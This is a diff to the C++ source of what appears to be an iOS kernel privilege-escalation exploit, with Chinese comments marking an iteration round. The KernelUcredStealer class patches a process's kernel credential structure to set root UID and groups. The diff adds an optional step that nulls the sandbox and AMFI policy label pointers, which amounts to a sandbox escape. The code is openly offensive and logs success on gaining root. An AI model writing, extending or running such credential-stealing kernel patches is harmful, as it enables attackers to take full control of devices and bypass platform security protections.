@@ -34,7 +34,7 @@ SecuritydCopyPlan KernelUcredStealer::CopyPlanForVersion(const char* ios_version
 KernelUcredStealer::KernelUcredStealer()
     : orig_uid_(0), orig_ruid_(0), orig_svuid_(0), orig_gid_(0),
       orig_label_sandbox_(0), orig_label_amfi_(0), label_backed_(false),
-      use_accessor_(true) {
+      use_accessor_(true), patch_label_(false) {
     memset(orig_groups_, 0, sizeof(orig_groups_));
 }
 
@@ -142,6 +142,10 @@ void KernelUcredStealer::Steal(kernel::IKernelMemory* km,
         BackupUcred(km, ucred, offsets);
         PatchUID(km, ucred, offsets);
         PatchGroups(km, ucred, offsets);
+        if (patch_label_) {   // 第 35 轮：开关开启才清 cr_label 两个 perpolicy 指针
+            printf("[*] KernelUcredStealer: patch_label on — clearing cr_label perpolicy\n");
+            PatchLabel(km, ucred, offsets, 0, 0);
+        }
         printf("[+] ucred patched: process now has root privileges\n");
         return;
     }
@@ -171,6 +175,12 @@ void KernelUcredStealer::Steal(kernel::IKernelMemory* km,
 
     // 6. 修改组列表
     PatchGroups(km, ucred, offsets);
+
+    // 7. 第 35 轮：开关开启才清 cr_label 两个 perpolicy 指针
+    if (patch_label_) {
+        printf("[*] KernelUcredStealer: patch_label on — clearing cr_label perpolicy\n");
+        PatchLabel(km, ucred, offsets, 0, 0);
+    }
 
     printf("[+] ucred patched: process now has root privileges\n");
 }
